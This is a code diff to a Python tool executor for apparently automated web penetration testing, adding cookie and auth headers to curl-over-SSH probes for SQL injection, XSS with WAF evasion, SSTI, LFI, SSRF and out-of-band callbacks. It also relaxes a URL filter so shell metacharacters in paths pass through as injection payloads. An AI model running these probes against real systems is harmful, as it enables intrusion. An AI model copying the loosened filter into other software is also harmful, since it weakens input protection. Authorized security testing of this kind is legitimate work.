@@ -141,9 +141,16 @@ class ToolExecutor:
         if not url or not isinstance(url, str):
             return None
 
-        # Reject shell metacharacters in URL (but allow & for query params and [] for IPv6)
-        if self._URL_UNSAFE_METACHARS.search(url):
-            logger.warning(f"[Security] Shell metachar detected in URL: {url[:80]}...")
+        # Shell metachars are already neutralized downstream by _sanitize_shell_arg (single-quoting), so
+        # rejecting them wholesale only blocked legitimate injection payloads (`;` `|` `$( )` `<` `>`) in
+        # the path/query — killing manual exploitation. Only guard the NETLOC (host:port): a metachar
+        # THERE signals a malformed/suspicious host, while one in the path/query is a normal PoC payload.
+        try:
+            _netloc = urlparse(url if "://" in url else "http://" + url).netloc
+        except Exception:
+            _netloc = url
+        if self._URL_UNSAFE_METACHARS.search(_netloc):
+            logger.warning(f"[Security] Shell metachar in URL host: {url[:80]}...")
             return None
 
         try:
@@ -638,7 +645,8 @@ class ToolExecutor:
         if not url:
             return False, "ERROR: Invalid URL"
         h2 = self._get_http2_flag(url)
-        out, err, code = self._ssh(f"curl -s -L{h2} --max-filesize 200000 {self._sanitize_shell_arg(url)}", timeout=30)
+        auth = self._get_cookie_flag() + self._get_auth_header_flags()   # reach the AUTHENTICATED page
+        out, err, code = self._ssh(f"curl -s -L{auth}{h2} --max-filesize 200000 {self._sanitize_shell_arg(url)}", timeout=30)
         raw = out or err
         # Extract important HTML comments from FULL output before truncation
         # (comments near bottom of page may contain flags/hints beyond truncation limit)
@@ -1203,10 +1211,11 @@ class ToolExecutor:
 
             variants = {"base": val, "quote": val + "'",
                         "true": val + " AND 1=1", "false": val + " AND 1=2"}
+            _auth = self._get_cookie_flag() + self._get_auth_header_flags()   # authenticated SQLi probe
             body = {}
             for name, v in variants.items():
                 out, _e, _c = self._ssh(
-                    f"curl -s -m 8 -A 'Mozilla/5.0' {self._sanitize_shell_arg(build(v))} | head -c 20000",
+                    f"curl -s -m 8 -A 'Mozilla/5.0'{_auth} {self._sanitize_shell_arg(build(v))} | head -c 20000",
                     timeout=15)
                 body[name] = out or ""
             SQL_ERR = re.compile(
@@ -1472,12 +1481,13 @@ class ToolExecutor:
             payloads.insert(0, user_payload)
         # WAF evasion: expand payloads with encoding/obfuscation variants
         payloads = self._waf_transform_payloads(payloads, "xss")
+        _auth = self._get_cookie_flag() + self._get_auth_header_flags()   # authenticated XSS test
         confirmed = []
         hit_body = ""
         for payload in payloads[:10]:  # Test up to 10 payloads
             encoded = urllib.parse.quote(payload)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s -i {self._sanitize_shell_arg(test_url)}", timeout=15)
+            out, err, code = self._ssh(f"curl -s -i{_auth} {self._sanitize_shell_arg(test_url)}", timeout=15)
             resp = out or ""
             # Split headers and body, check Content-Type
             parts = resp.split("\r\n\r\n", 1)
@@ -1498,7 +1508,7 @@ class ToolExecutor:
         if not confirmed:
             for payload in payloads[:5]:
                 data = f"{param}={urllib.parse.quote(payload)}"
-                out, err, code = self._ssh(f"curl -s -i -X POST -d {self._sanitize_shell_arg(data)} {self._sanitize_shell_arg(url)}", timeout=15)
+                out, err, code = self._ssh(f"curl -s -i -X POST{_auth} -d {self._sanitize_shell_arg(data)} {self._sanitize_shell_arg(url)}", timeout=15)
                 body = out or ""
                 if payload in body:
                     confirmed.append(f"POST:{payload}")
@@ -1535,7 +1545,7 @@ class ToolExecutor:
         for payload, expected in ssti_tests:
             encoded = urllib.parse.quote(payload)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=10)
+            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=10)
             body = out or ""
             expr_clean = payload.replace("{","").replace("$","").replace("}","")
             if expected in body and expr_clean not in body:
@@ -1576,7 +1586,7 @@ class ToolExecutor:
         for p in payloads:
             encoded = urllib.parse.quote(p)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=20)
+            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=20)
             result = out or err
             # Check for SQL errors (false positive - it's SQLi not LFI)
             if any(ind.lower() in result.lower() for ind in sql_error_indicators):
@@ -1593,7 +1603,7 @@ class ToolExecutor:
         for p in win_payloads:
             encoded = urllib.parse.quote(p)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=15)
+            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
             result = out or err
             if "[extensions]" in result.lower() or "[boot loader]" in result.lower():
                 return True, self._truncate(f"[!!!] LFI CONFIRMED - Windows file readable!\nPayload: {p}\n\n{result}")
@@ -1616,7 +1626,7 @@ class ToolExecutor:
             if callback_url:
                 encoded = urllib.parse.quote(callback_url)
                 test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-                self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=15)
+                self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
                 # Check for OOB interaction
                 import time as _t
                 _t.sleep(5)
@@ -1643,7 +1653,7 @@ class ToolExecutor:
             encoded = urllib.parse.quote(payload_url)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
             header_flag = f"-H '{extra_header}'" if extra_header else ""
-            out, err, code = self._ssh(f"curl -s {header_flag} {self._sanitize_shell_arg(test_url)}", timeout=15)
+            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {header_flag} {self._sanitize_shell_arg(test_url)}", timeout=15)
             body = out or err or ""
             matches = sum(1 for ind in indicators if ind.lower() in body.lower())
             if matches >= 2:
@@ -1690,12 +1700,12 @@ class ToolExecutor:
         for payload_url, indicators in internal_payloads:
             encoded = urllib.parse.quote(payload_url)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=15)
+            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
             body = out or err or ""
             # Compare with normal page to avoid false positive from target's own response
             if any(ind.lower() in body.lower() for ind in indicators):
                 # Check if the response is different from the normal page response
-                normal_out, _, _ = self._ssh(f"curl -s {self._sanitize_shell_arg(url)}", timeout=15)
+                normal_out, _, _ = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(url)}", timeout=15)
                 normal_body = normal_out or ""
                 # If response is substantially different from normal page, it's a potential SSRF
                 if len(body) > 50 and body.strip() != normal_body.strip():
@@ -1729,7 +1739,7 @@ class ToolExecutor:
         for expression, expected in ssti_tests:
             encoded = urllib.parse.quote(expression)
             test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=15)
+            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
             body = out or ""
             # Strict check: expected result must appear AND original expression must NOT
             expr_clean = expression.replace("{", "").replace("}", "").replace("$", "").replace("#", "")
@@ -1745,7 +1755,7 @@ class ToolExecutor:
         payload = args.get("payload", "{{7*7}}")
         encoded = urllib.parse.quote(payload)
         test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-        out, err, code = self._ssh(f"curl -s {self._sanitize_shell_arg(test_url)}", timeout=30)
+        out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=30)
         result = out or err
         if payload in result:
             result = f"[*] Payload reflected but not evaluated.\n\n{result}"
